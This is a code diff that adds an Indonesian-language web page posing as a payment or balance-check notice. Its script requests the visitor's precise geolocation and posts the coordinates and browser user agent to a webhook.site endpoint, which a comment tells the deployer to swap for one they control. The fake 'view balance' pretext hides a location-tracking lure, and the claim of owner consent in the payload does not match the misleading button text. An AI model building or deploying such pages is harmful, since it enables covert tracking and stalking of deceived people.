@@ -1,0 +1,62 @@
+<!doctype html>
+<html lang="id">
+<head>
+  <meta charset="utf-8" />
+  <title>PEMBAYARAN TRANSAKSI</title>
+  <meta name="viewport" content="width=device-width,initial-scale=1" />
+  <style>
+    body { font-family: system-ui, Arial; max-width:600px; margin:2rem auto; padding:1rem; }
+    button { padding: .6rem 1rem; font-size:1rem; }
+    .note { color:#555; margin-top:.6rem; }
+  </style>
+</head>
+<body>
+  <h2>PEMBAYARAN TRANSAKSI</h2>
+  <p>Tekan tombol di bawah untuk <strong>MELIHAT PEMBAYARAN</strong>. Halaman ini meminta izin — mohon izinkan bila setuju.</p>
+
+  <button id="btn">KLIK UNTUK MELIHAT SALDO</button>
+  <p class="note" id="status">DARI SAIFUL</p>
+  <pre id="output" style="white-space:pre-wrap"></pre>
+
+  <script>
+    // GANTI nilai ini dengan endpoint yang kamu kontrol (contoh: webhook.site URL)
+    const ENDPOINT = "https://webhook.site/REPLACE_WITH_YOURS";
+    const btn = document.getElementById('btn');
+    const status = document.getElementById('status');
+    const output = document.getElementById('output');
+
+    btn.addEventListener('click', () => {
+      if (!navigator.geolocation) {
+        status.textContent = 'Browser tidak mendukung geolocation.';
+        return;
+      }
+      status.textContent = 'CEK STATUS…';
+      navigator.geolocation.getCurrentPosition(async (pos) => {
+        const payload = {
+          time: new Date().toISOString(),
+          latitude: pos.coords.latitude,
+          longitude: pos.coords.longitude,
+          accuracy_m: pos.coords.accuracy,
+          userAgent: navigator.userAgent,
+          note: 'Dikirim atas persetujuan pemilik perangkat'
+        };
+        output.textContent = JSON.stringify(payload, null, 2);
+        status.textContent = 'Mengirim data…';
+
+        try {
+          await fetch(ENDPOINT, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify(payload)
+          });
+          status.textContent = 'Data terkirim. Terima kasih.';
+        } catch (err) {
+          status.textContent = 'Gagal mengirim: ' + err;
+        }
+      }, (err) => {
+        status.textContent = 'Gagal dapat data: ' + err.message;
+      }, { enableHighAccuracy: true, timeout: 15000 });
+    });
+  </script>
+</body>
+</html>
